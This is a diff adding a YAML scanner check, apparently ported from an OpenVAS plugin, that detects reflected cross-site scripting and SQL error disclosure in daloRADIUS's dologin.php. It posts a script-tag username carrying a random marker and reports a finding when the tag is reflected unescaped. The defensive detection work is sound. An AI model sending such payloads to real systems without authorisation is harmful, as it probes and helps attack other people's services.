@@ -1,0 +1,102 @@
+# daloRADIUS <= 0.9.9 — reflected XSS and SQL error disclosure on dologin.php
+#
+# The operator login handler dologin.php echoes the submitted operator_user back unescaped, inside the page that
+# also prints the failed query (radius.operators). A script tag in the username is therefore reflected verbatim.
+#
+# Detection (QoD 70, non-destructive: one failed login):
+#   1. /login.php under /, /radius or /daloradius must show the daloRADIUS login page.
+#   2. POST /dologin.php with operator_user=<script>alert('noctis<random>')</script> must answer 200 with that
+#      script tag reflected unescaped, together with the "radius.operators" table name of the query error.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_daloradius_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a random marker inside the payload, so a static page cannot match by coincidence.
+uid: 1c1e78d9-7af3-43a1-881c-88302237a921
+name: "daloRADIUS dologin.php operator_user reflected cross-site scripting"
+description: |
+  The daloRADIUS web management login handler (dologin.php) reflects the operator_user parameter without
+  escaping it and discloses the failed SQL query, which allows cross-site scripting against operators.
+
+  This check opens the login page to identify daloRADIUS, then submits a failed login whose username is a
+  script tag carrying a random marker. The issue is reported when the reply is HTTP 200, contains the script tag
+  unescaped and also contains the radius.operators table name from the query error.
+cves: []
+severity: high
+category: xss
+confidence_base: 0.30
+tags: [daloradius, xss, sql-error]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2013/gb_daloradius_mult_vuln.nasl (GPL-2.0-only)
+  - "https://www.daloradius.com/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ marker: m, tag: "<script>alert('" + m + "')</script>", enc: "%3Cscript%3Ealert%28%27" + m + "%27%29%3C%2Fscript%3E" }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/radius", "/daloradius"]
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+
+  - id: login-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/login.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: page.status == 200 && type_of(page.body) == "string" && stridx(page.body, ">daloRADIUS<") >= 0 && stridx(page.body, "> daloRADIUS Copyright") >= 0 }
+
+  - id: submit
+    action: http_request
+    method: POST
+    path: "{{dir}}/dologin.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "operator_user={{sc.enc}}&operator_pass=&location=default"
+    condition: "g.ok"
+    store_as: resp
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: g.ok && resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && stridx(resp.body, "radius.operators") >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "daloRADIUS dologin.php reflected cross-site scripting"
+        description: "A failed login to dologin.php with a script tag as operator_user returned the tag unescaped together with the radius.operators query error: the operator login reflects its input and is open to cross-site scripting."
+        remediation: "Upgrade daloRADIUS to a release that escapes the login parameters, and do not expose its web management interface to untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "POST {{dir}}/dologin.php reflected {{sc.tag}} unescaped with radius.operators in the reply"
+      stop: true
